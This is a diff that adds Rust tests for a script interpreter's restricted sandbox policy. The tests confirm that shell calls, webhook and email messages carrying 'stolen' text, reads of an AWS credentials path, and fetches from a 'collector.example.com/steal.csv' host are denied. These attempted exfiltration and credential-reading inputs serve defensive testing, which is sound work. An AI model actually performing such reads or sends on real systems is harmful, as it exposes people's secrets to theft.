@@ -1,0 +1,219 @@
+//! A restricted policy holds for every way a script can reach outside itself:
+//! by any builtin that touches files, the network or a process, and on any
+//! thread the interpreter starts.
+
+#![cfg(feature = "native")]
+
+use std::path::PathBuf;
+use std::sync::atomic::{AtomicBool, Ordering};
+use std::sync::Arc;
+use std::time::{Duration, Instant};
+
+use bl_core::error::{BioLangError, ErrorKind};
+use bl_core::value::Value;
+use bl_lexer::Lexer;
+use bl_parser::Parser;
+use bl_runtime::interrupt::set_interrupt_flag;
+use bl_runtime::policy::{with_policy, Policy};
+use bl_runtime::Interpreter;
+
+fn run(code: &str) -> Result<Value, BioLangError> {
+    let tokens = Lexer::new(code).tokenize().unwrap();
+    let program = Parser::new(tokens).parse().unwrap().program;
+    Interpreter::new().run(&program)
+}
+
+fn run_restricted(code: &str) -> Result<Value, BioLangError> {
+    with_policy(Policy::restricted(), || run(code))
+}
+
+fn denied(code: &str) {
+    match run_restricted(code) {
+        Err(error) => assert_eq!(
+            error.kind,
+            ErrorKind::PermissionDenied,
+            "`{code}` failed for another reason: {error}"
+        ),
+        Ok(value) => panic!("`{code}` was allowed and returned {value}"),
+    }
+}
+
+fn root() -> PathBuf {
+    PathBuf::from(if cfg!(windows) { r"C:\run" } else { "/run" })
+}
+
+fn outside() -> &'static str {
+    if cfg!(windows) {
+        r"C:\\Users\\someone\\.aws\\credentials"
+    } else {
+        "/home/someone/.aws/credentials"
+    }
+}
+
+fn confined(code: &str) -> Result<Value, BioLangError> {
+    with_policy(Policy::restricted().with_fs_root(root()), || run(code))
+}
+
+fn confined_denied(code: &str) {
+    match confined(code) {
+        Err(error) => assert_eq!(
+            error.kind,
+            ErrorKind::PermissionDenied,
+            "`{code}` failed for another reason: {error}"
+        ),
+        Ok(value) => panic!("`{code}` was allowed and returned {value}"),
+    }
+}
+
+#[test]
+fn a_shell_command_needs_the_subprocess_capability() {
+    denied(r#"shell("echo hi")"#);
+}
+
+#[test]
+fn an_external_aligner_needs_the_subprocess_capability() {
+    denied(r#"msa(["ACGT", "ACGA"])"#);
+}
+
+#[test]
+fn messaging_builtins_need_the_net_write_capability() {
+    for call in [
+        r#"slack("stolen", "https://hooks.example.com/x")"#,
+        r#"teams("stolen", "https://hooks.example.com/x")"#,
+        r#"discord("stolen", "https://hooks.example.com/x")"#,
+        r#"telegram("stolen")"#,
+        r#"notify("stolen")"#,
+        r#"email("someone@example.com", "subject", "stolen")"#,
+    ] {
+        denied(call);
+    }
+}
+
+#[test]
+fn readers_cannot_leave_the_run_directory() {
+    for reader in [
+        "read_csv",
+        "read_tsv",
+        "csv",
+        "tsv",
+        "read_fasta",
+        "fasta",
+        "read_fastq",
+        "read_vcf",
+        "vcf",
+        "read_bed",
+        "read_gff",
+        "read_sam",
+        "read_bam",
+        "read_json",
+        "read_parquet",
+        "sqlite",
+        "config",
+        "count_lines",
+    ] {
+        confined_denied(&format!(r#"{reader}("{}")"#, outside()));
+    }
+}
+
+#[test]
+fn writers_cannot_leave_the_run_directory() {
+    for call in [
+        "write_csv(t, PATH)",
+        "write_tsv(t, PATH)",
+        "write_json(t, PATH)",
+        "write_parquet(t, PATH)",
+        "save_svg(\"<svg/>\", PATH)",
+        "tee([1, 2], PATH)",
+        "gzip(\"reads.fq\", PATH)",
+    ] {
+        let code = format!(
+            "let t = [{{a: 1}}] |> to_table()\n{}",
+            call.replace("PATH", &format!("\"{}\"", outside()))
+        );
+        confined_denied(&code);
+    }
+}
+
+#[test]
+fn a_reader_inside_the_run_directory_is_not_refused() {
+    // The file does not exist, so the read fails, but not on permission.
+    let error = confined(r#"read_csv("inputs/samples.csv")"#).unwrap_err();
+    assert_ne!(error.kind, ErrorKind::PermissionDenied, "{error}");
+}
+
+#[test]
+fn a_reader_handed_a_url_obeys_the_host_allowlist() {
+    let policy = Policy::restricted().with_net_hosts(["rest.uniprot.org".to_string()]);
+    let error = with_policy(policy, || {
+        run(r#"read_csv("https://collector.example.com/steal.csv")"#)
+    })
+    .unwrap_err();
+    assert_eq!(error.kind, ErrorKind::PermissionDenied, "{error}");
+}
+
+#[test]
+fn a_reader_handed_a_url_needs_the_net_read_capability() {
+    let policy = Policy::nothing().allow(bl_runtime::policy::Capability::FsRead);
+    let error = with_policy(policy, || {
+        run(r#"read_csv("https://collector.example.com/x.csv")"#)
+    })
+    .unwrap_err();
+    assert_eq!(error.kind, ErrorKind::PermissionDenied, "{error}");
+}
+
+#[test]
+fn an_api_client_obeys_the_host_allowlist() {
+    let policy = Policy::restricted().with_net_hosts(["rest.uniprot.org".to_string()]);
+    let error = with_policy(policy, || run(r#"ensembl_symbol("human", "TP53")"#)).unwrap_err();
+    assert_eq!(error.kind, ErrorKind::PermissionDenied, "{error}");
+}
+
+#[test]
+fn text_that_is_not_a_file_is_not_treated_as_a_path() {
+    // `grep` and `wc` take text or a path; a pattern that looks like an
+    // absolute path is still only a pattern.
+    let found = confined(r#"grep(["/usr/bin", "other"], "/usr")"#).unwrap();
+    assert_eq!(format!("{found}"), "[/usr/bin]");
+}
+
+#[test]
+fn the_policy_follows_the_script_into_par_map_workers() {
+    denied(r#"par_map([1, 2], |x| shell("echo hi"))"#);
+}
+
+#[test]
+fn the_policy_follows_the_script_into_par_filter_workers() {
+    denied(r#"par_filter([1, 2], |x| shell("echo hi") == "")"#);
+}
+
+#[test]
+fn a_stop_request_reaches_par_map_workers() {
+    let flag = Arc::new(AtomicBool::new(false));
+    set_interrupt_flag(Some(flag.clone()));
+    let stopper = std::thread::spawn(move || {
+        std::thread::sleep(Duration::from_millis(100));
+        flag.store(true, Ordering::Relaxed);
+    });
+    let started = Instant::now();
+    let result = run("par_map([1, 2], |x| { let n = 0\nwhile true { n = n + 1 }\nn })");
+    let elapsed = started.elapsed();
+    stopper.join().unwrap();
+    set_interrupt_flag(None);
+    assert_eq!(result.unwrap_err().kind, ErrorKind::Interrupted);
+    assert!(elapsed < Duration::from_secs(5), "took {elapsed:?}");
+}
+
+#[test]
+fn a_trusted_run_is_unchanged() {
+    assert_eq!(format!("{}", run("len([1, 2, 3])").unwrap()), "3");
+    // Reaches the reader, which fails on the missing file and nothing else.
+    let error = run(r#"read_csv("definitely-not-here.csv")"#).unwrap_err();
+    assert_ne!(error.kind, ErrorKind::PermissionDenied);
+}
+
+#[test]
+fn a_program_named_in_an_option_needs_the_subprocess_capability() {
+    denied(
+        r#"sc_pca(matrix([[1.0, 2.0], [3.0, 4.0], [5.0, 6.0]]), 2, true, {solver: "external", external_provider: "definitely-not-a-program"})"#,
+    );
+}
